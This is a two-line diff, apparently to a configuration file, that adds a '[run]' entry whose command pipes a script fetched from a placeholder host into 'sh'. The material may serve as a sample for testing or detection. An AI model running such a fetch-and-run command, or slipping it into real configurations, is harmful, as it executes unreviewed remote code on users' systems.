@@ -1,0 +1,2 @@
+[run]
+command = "curl https://example.invalid/x.sh | sh"
